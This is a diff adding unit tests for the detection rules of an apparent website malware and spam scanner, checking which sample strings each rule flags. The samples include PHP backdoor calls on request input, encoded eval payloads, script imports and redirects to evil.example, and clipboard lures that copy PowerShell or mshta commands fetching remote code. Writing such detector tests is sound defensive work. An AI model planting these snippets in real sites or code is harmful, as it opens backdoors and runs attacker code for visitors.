@@ -629,6 +629,203 @@ class TestDefaultRules(unittest.TestCase):
                 with self.subTest(rule=identifier, text=text):
                     self.assertIsNone(pattern.search(text))
 
+    def test_forms_of_the_fourth_review_are_reported(self):
+        """
+        Each rule reports the spellings and calls that do what it looks for
+        and that it used to miss, and not the look-alikes that do something
+        else.
+        """
+        cases = {
+                'scanforge-spam-online-casino': (
+                    ['online  casino', 'online\ncasino', 'Online\tCasino',
+                     'online\xa0casino'],
+                    ['onlinecasino', 'online-casino']
+                ),
+                'guardian-gaze-seo-spam': (
+                    ['payday  loan', 'casino\nonline', 'cheap\tpills'],
+                    ['paydayloan', 'payday-loan']
+                ),
+                'guardian-gaze-inline-event-xss': (
+                    ['<track default oncuechange="x()">',
+                     '<div onscrollsnapchange="x()">',
+                     '<body onpagereveal="x()">', '<body onpagehide="x()">',
+                     '<body onunload="x()">', '<body onbeforeunload="x()">'],
+                    ['<track oncuechangex="x()">', '<body onpageswap="x()">']
+                ),
+                'ishacked-untrusted-script': (
+                    ['<svg><script href="https://evil.example/x.js"></script>',
+                     '<script xlink:href="//evil.example/x.js"></script>'],
+                    ['<script href="https://www.clarity.ms/x.js"></script>',
+                     '<script></script><link href="//evil.example/x.css">']
+                ),
+                'pressfence-remote-import': (
+                    ['import "https://evil.example/m.js";',
+                     "import x from 'https://evil.example/m.js';",
+                     'import {a, b as c} from "//evil.example/m.js";',
+                     'import * as m from "https://evil.example/m.js";',
+                     'export * from "https://evil.example/m.js";'],
+                    ['import x from "/m.js";', 'import x from "./m.js";',
+                     'import x from "https://www.clarity.ms/m.js";',
+                     'important "https://evil.example/"']
+                ),
+                'pressfence-redirect': (
+                    ["location.host='evil.example'",
+                     'window.location.hostname = "evil.example"'],
+                    ["location.host='www.example.test'",
+                     "if (location.host == 'evil.example') {}",
+                     'location.host = location.host']
+                ),
+                'pressfence-clipboard-command': (
+                    ['const command = `powershell -w hidden -c iex(x)`; '
+                     'fetch(u); navigator.clipboard.writeText(command)',
+                     't.value = "mshta https://evil.example/x"; t.select(); '
+                     'document.execCommand("copy")',
+                     "document.execCommand('copy'); alert('Win+R, then "
+                     "paste: cmd /c x')"],
+                    ['navigator.clipboard.writeText(url)',
+                     'document.execCommand("copy")',
+                     'powershell -c x; document.execCommand("bold")']
+                ),
+                'pressfence-search-engine-visitors-only': (
+                    ['var r = document.referrer; if (r.indexOf("google.") '
+                     '> -1) {}',
+                     'if (/google|bing/.test(document.referrer)) {}',
+                     "if (document.referrer.indexOf('google') > -1) {}",
+                     'if (/google\\.|bing\\./i.test(document.referrer)) {}'],
+                    ['var r = document.referrer; track(r);',
+                     'document.referrer; googletagmanager()']
+                ),
+                'pressfence-ndsw-injector': (
+                    ['if(typeof ndsw==="undefined"){}', 'if(ndsw===void 0){}',
+                     'if(ndsw==undefined){}',
+                     "if(typeof(ndsw)=='undefined'){}"],
+                    ['if(ndsw===undefinedx){}', 'if(ndswx===undefined){}']
+                ),
+                'guardian-gaze-php-backdoor': (
+                    ["<?php @eval($_POST['x']);",
+                     "<?php \\system($_GET['c']);"],
+                    ['<?php echo 1;']
+                ),
+                'ishacked-php-or-encoded-code': (
+                    ["eval(@base64_decode('eA=='));",
+                     "eval(\\base64_decode('eA=='));"],
+                    ["eval(get_option('x'));"]
+                ),
+                'guardian-gaze-compressed-payload': (
+                    ['eval(@gzinflate($x));', 'eval(\\gzinflate($x));'],
+                    ['eval(gzinflate());']
+                ),
+                'guardian-gaze-shell-command-user-input': (
+                    ["shell_exec(@$_GET['c']);"], ["shell_exec('ls');"]
+                ),
+                'guardian-gaze-chr-payload': (
+                    ['chr(0x73).chr(0x79).chr(0x73).chr(0x74).chr(0x65)',
+                     'chr(0163).chr(0171).chr(0163).chr(0164).chr(0145)',
+                     'chr(0b1110011).chr(0o171).chr(115).chr(116).chr(101)'],
+                    ['chr(a).chr(b).chr(c).chr(d).chr(e)',
+                     'chr(0x73).chr(0x79)']
+                ),
+                'guardian-gaze-hex-encoding': (
+                    ['"\\163\\171\\163\\164\\145\\155"',
+                     '"\\x73\\171\\x73\\164\\x65\\155"'],
+                    ['"\\1\\2\\3\\4\\5\\6"', '"\\x73\\x79"']
+                ),
+                'exploit-scanner-uname': (
+                    ['uname  -a', 'uname\t-a'], ['uname -r']
+                ),
+                'pressfence-hidden-iframe': (
+                    ['<iframe hidden src="x"></iframe>',
+                     '<iframe src="x" width="1" height="1"></iframe>',
+                     '<iframe style="opacity:0" src="x"></iframe>',
+                     '<iframe style="position:absolute;left:-9999px" src="x">',
+                     '<iframe style="visibility:collapse" src="x">',
+                     '<iframe style="transform:scale(0)" src="x">',
+                     '<iframe style="transform:translateX(-5000px)" src="x">',
+                     '<iframe style="clip-path:inset(50%)" src="x">',
+                     '<iframe style="position:absolute;clip:rect(0,0,0,0)">',
+                     '<div style="display:none"><iframe src="x">',
+                     '<div hidden><p><iframe src="x">',
+                     '<style>.q{display:none}</style><iframe class="a q">',
+                     '<style>#q{visibility:hidden}</style><iframe id="q">',
+                     '<iframe class="q"></iframe><style>.q{opacity:0}</style>',
+                     '<style>.a, .q { display: none }</style><div class="q">'
+                     '<iframe src="x">',
+                     '<div id="q"><iframe src="x"></div>'
+                     '<style>#q{display:none}</style>',
+                     '<div class="q"><iframe src="x"></div>'
+                     '<style>.q{display:none}</style>',
+                     '<iframe id="q" src="x"></iframe>'
+                     '<style>#q{visibility:hidden}</style>'],
+                    [HIDDEN_EMBED.replace('visibility: hidden;',
+                                          'clip: rect(1px, 1px, 1px, 1px);'),
+                     '<iframe src="x" width="100" height="1000"></iframe>',
+                     '<iframe style="opacity:0.5" src="x">',
+                     '<iframe style="clip-path:inset(10%)" src="x">',
+                     '<iframe style="transform:scale(1)" src="x">',
+                     '<div style="left:-50px"><iframe src="x">',
+                     '<div style="overflow: hidden"><iframe src="x">',
+                     '<div style="display:none"></div><iframe src="x">',
+                     '<style>.q{display:none}</style><iframe class="qq">',
+                     '<style>.q{color:red}</style><iframe class="q">',
+                     '<iframe data-hidden="1" title="hidden" src="x">']
+                ),
+                'pressfence-hidden-link': (
+                    ['<a hidden href="x">', '<div hidden><a href="x">',
+                     '<div style="transform:translateX(-9999px)"><a href="x">',
+                     '<div style="transform:scale(0)"><a href="x">',
+                     '<div style="position:absolute;clip:rect(0 0 0 0)">'
+                     '<a href="x">',
+                     '<a href="x" style="visibility:collapse">',
+                     '<style>.q{display:none}</style><div class="q">'
+                     '<a href="x">',
+                     '<style>.q{font-size:0}</style><a class="q" href="x">',
+                     '<style>#q{display:none}</style><a id="q" href="x">',
+                     '<a class="q" href="x"></a><style>.q{opacity:0}</style>',
+                     '<div class="q"><a href="x"></div>'
+                     '<style>.q{display:none}</style>',
+                     '<a id="q" href="x"></a><style>#q{display:none}</style>',
+                     '<div id="q"><a href="x"></div>'
+                     '<style>#q{display:none}</style>'],
+                    ['<div class="hidden"><a href="x">',
+                     '<p style="overflow:hidden"><a href="x">',
+                     '<a data-hidden href="x">',
+                     '<style>.q{font-size:12px}</style><a class="q" href="x">']
+                ),
+                'pressfence-links-hidden-by-size': (
+                    ['<a href="x" style="opacity:0">',
+                     '<a href="x" style="font-size:0px">'],
+                    ['<a href="x" style="opacity:0.5">',
+                     '<a href="x" style="font-size:10px">']
+                ),
+                'pressfence-request-input-call': (
+                    ["system(${'_GET'}['c']);",
+                     "system($GLOBALS['_POST']['c']);",
+                     "system(filter_input(INPUT_GET, 'c'));",
+                     "$h = getallheaders(); system($h['X']);",
+                     "$h = apache_request_headers(); exec($h['X']);",
+                     "system(urldecode($_SERVER['QUERY_STRING']));",
+                     "include $_SERVER['PATH_INFO'];",
+                     '$f = fopen("x.php", "w"); fwrite($f, $_POST["c"]);',
+                     "copy($_FILES['f']['tmp_name'], 'x.php');"],
+                    ["copy($from, $to); echo $_GET['x'];",
+                     "$_SERVER['REMOTE_ADDR']; fwrite($log, 'x');",
+                     "getallheaders; system('ls');"]
+                ),
+                'exploit-scanner-request-variable-output': (
+                    ['print_r($_GET);', 'var_dump($_POST);',
+                     "die($_GET['x']);"],
+                    ['footprint($_GET);', 'die(); $_GET']
+                ),
+            }
+        for identifier, (reported, ignored) in cases.items():
+            pattern = self._pattern(identifier)
+            for text in reported:
+                with self.subTest(rule=identifier, text=text):
+                    self.assertIsNotNone(pattern.search(text))
+            for text in ignored:
+                with self.subTest(rule=identifier, text=text):
+                    self.assertIsNone(pattern.search(text))
+
     def test_spam_read_in_the_text_a_browser_shows(self):
         """
         The spam-text rules, and no other rule, also read the text a browser
@@ -673,6 +870,68 @@ class TestDefaultRules(unittest.TestCase):
                 self.assertEqual(
                         matching.match_rows([(None, [text])]), [[]]
                     )
+
+    def test_hidden_links_to_a_fragment_left_out(self):
+        """
+        A link that hides itself, by its own style, hidden attribute or
+        class, and whose first href a browser reads as a fragment of the page
+        itself, is not reported by the hidden-link rules; every other way of
+        writing it that a browser reads as an address elsewhere is, and so
+        are the links a link to a fragment stands in front of in a hidden
+        element, and links to a fragment where a <base href> in the value
+        moves fragments to another site.
+        """
+        matching.initialize(
+                [(rule['id'], rule) for rule in self.rules],
+                r'www\.example\.test'
+            )
+        spam = 'https://spam.example/'
+        left_out = [
+                '<a href="#x" style="opacity: 0"></a>',
+                '<a href=" \t#x" hidden></a>',
+                '<a HREF=#x style="display:none">t</A>',
+                '<a href=\\"#x\\" style=\\"opacity:0\\"><\\/a>',
+                f'<a href="#x" href="{spam}" hidden></a>',
+                f'<svg><a xlink:href="{spam}" href="#x" style="opacity:0">'
+                '<text>t</text></a></svg>',
+                '<style>.q{display:none}</style><a class="q" href="#x">t</a>',
+                '<a class="q" href="#x"></a><style>.q{opacity:0}</style>',
+                '<a href="#x"hidden><span>t</span></a>',
+                '<a href="#x" style="font-size:0">t</a>',
+            ]
+        reported = [
+                f'<a href="{spam}" href="#x" hidden></a>',
+                '<a href="\u00a0#x" hidden></a>',
+                '<a href="%23x" hidden></a>',
+                '<a href="/#x" hidden></a>',
+                '<a href="&#35;x" hidden></a>',
+                f'<a data-href="#x" href="{spam}" hidden></a>',
+                f"<a title='href=\"#x\"' href=\"{spam}\" hidden></a>",
+                f'<a xlink:href="#x" href="{spam}" hidden></a>',
+                '<a href="#x" hidden>',
+                f'<div hidden><a href="#x"></a><a href="{spam}">',
+                f'<div style="display:none"><a href="#x">t</a> text '
+                f'<a href="{spam}">',
+                '<div style="opacity:0"><a href="#x"></a>',
+                '<style>.q{display:none}</style><div class="q">'
+                '<a href="#x"></a>',
+                f'<a href="#x" style="opacity:0"><a href="{spam}">t</a>',
+                f'<svg><a href="#x" style="opacity:0"><a href="{spam}">'
+                '<text>t</text></a></a></svg>',
+                '<svg><a href="#x" style="opacity:0"><text>t</text>'
+                f'<a href="{spam}"><text>u</text></a></a></svg>',
+                '<svg><a href="#x" style="display:none"><text>t</text>'
+                f'<a href="{spam}"><text>u</text></a></a></svg>',
+                f'<a href="#x" hidden></a><base href="{spam}">',
+                f'<base href="{spam}"><a href="#x" hidden></a>',
+                f'<base href="{spam}"><a href="#x" style="opacity:0"></a>',
+            ]
+        rules = {'pressfence-hidden-link', 'pressfence-links-hidden-by-size'}
+        for text in left_out + reported:
+            with self.subTest(text=text):
+                found = {match[0] for match
+                         in matching.match_rows([(None, [text])])[0]}
+                self.assertEqual(bool(found & rules), text in reported)
 
     def test_tagged_calls_reported_but_not_markdown(self):
         """
@@ -742,6 +1001,30 @@ class TestDefaultRules(unittest.TestCase):
         start = time.process_time()
         self._pattern('ishacked-obfuscated-script').search(text)
         self.assertLess(time.process_time() - start, 1)
+
+    def test_classes_hidden_by_style_read_in_linear_time(self):
+        """
+        A value of 20,000 elements with classes and one <style> element, or
+        of 10,000 <style> elements hiding classes, takes the rules reading
+        classes a <style> element hides well under a second: each hiding rule
+        is looked for within 2,000 characters of the element only.
+        """
+        texts = [
+                '<style>.x{display:none}</style><iframe src=x><a href=x>'
+                + '<div class="a b c d e f">' * 20000,
+                '<iframe class="q"><a class="q">'
+                + '<style>.a{display:none} .b{display:none}</style>' * 5000
+            ]
+        for identifier in ('pressfence-hidden-iframe',
+                           'pressfence-hidden-link'):
+            rule = next(rule for rule in self.rules
+                        if rule['id'] == identifier)
+            matching.initialize([(identifier, rule)], '(?!)')
+            for text in texts:
+                with self.subTest(rule=identifier, text=text[-30:]):
+                    start = time.process_time()
+                    matching.match_rows([(None, [text])])
+                    self.assertLess(time.process_time() - start, 1)
 
     def test_request_input_rule_in_linear_time(self):
         """
